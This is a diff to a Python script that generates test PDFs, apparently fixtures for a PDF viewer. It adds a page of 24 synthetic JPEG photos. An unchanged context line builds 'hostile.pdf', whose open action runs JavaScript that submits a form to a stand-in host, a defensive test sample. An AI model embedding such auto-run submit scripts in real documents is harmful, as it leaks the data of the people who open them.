@@ -130,6 +130,30 @@ objs = one_page(hostile_text, b"<< /Font << /F1 5 0 R >> >>", extra_page=b"/Anno
 objs[0] = b"<< /Type /Catalog /Pages 2 0 R /OpenAction << /S /JavaScript /JS (app.alert('open script ran'); this.submitForm('https://example.invalid/form')) >> /Names << /JavaScript << /Names [(boot) << /S /JavaScript /JS (app.alert('name script ran')) >>] >> >> >>"
 write("hostile.pdf", pdf(objs))
 
+# 8. Image-heavy: one page of 24 distinct JPEG photos (gradient plus light noise), 4 by 6.
+photo_objs = [
+    b"<< /Type /Catalog /Pages 2 0 R >>",
+    b"<< /Type /Pages /Kids [3 0 R] /Count 1 >>",
+    None,
+    None,
+]
+names = []
+draws = []
+for i in range(24):
+    base = Image.linear_gradient("L").resize((900, 600))
+    tint = Image.merge("RGB", [base.point(lambda v, k=k: (v * (k + 1) + i * 37) % 256) for k in range(3)])
+    grain = Image.merge("RGB", [Image.effect_noise((900, 600), 20) for _ in range(3)])
+    photo = Image.blend(tint, grain, 0.25)
+    pb = io.BytesIO()
+    photo.save(pb, "JPEG", quality=85)
+    names.append(b"/P%d %d 0 R" % (i, 5 + i))
+    col, row = i % 4, i // 4
+    draws.append(b"q 135 0 0 90 %d %d cm /P%d Do Q" % (36 + col * 140, 680 - row * 110, i))
+    photo_objs.append((b"<< /Type /XObject /Subtype /Image /Width 900 /Height 600 /ColorSpace /DeviceRGB /BitsPerComponent 8 /Filter /DCTDecode >>", pb.getvalue()))
+photo_objs[2] = b"<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] /Resources << /XObject << " + b" ".join(names) + b" >> >> /Contents 4 0 R >>"
+photo_objs[3] = (b"<< >>", b"\n".join(draws))
+write("photos.pdf", pdf(photo_objs))
+
 # 7. Big: about BIG_MB of noise JPEG pages, for memory and first-page time.
 target = int(BIG_MB * 1024 * 1024)
 noise = Image.merge("RGB", [Image.effect_noise((2400, 1800), 90) for _ in range(3)])
